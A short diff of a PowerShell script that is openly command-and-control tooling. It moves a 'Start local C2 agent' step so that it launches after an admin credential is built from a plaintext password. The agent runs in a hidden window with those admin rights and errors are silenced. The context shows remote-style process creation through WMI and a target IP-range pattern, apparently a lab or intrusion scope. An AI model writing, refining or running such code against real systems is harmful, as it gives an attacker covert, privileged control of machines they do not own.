@@ -89,8 +89,6 @@ Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
     CommandLine = $camPath
 } | Out-Null
 
-# Start local C2 agent
-Start-Process -FilePath $Path -WindowStyle Hidden -Credential $adminCredential -ErrorAction SilentlyContinue
 
 try {
     # ----- Mutex -----
@@ -120,6 +118,9 @@ try {
         $adminUName,
         (ConvertTo-SecureString $adminPassword -AsPlainText -Force)
     )
+
+    # Start local C2 agent
+    Start-Process -FilePath $C2Path -WindowStyle Hidden -Credential $adminCredential -ErrorAction SilentlyContinue
 
     $allowedRangesPattern = "192.168.7[0-4].*"
     $selfMachine = $env:COMPUTERNAME
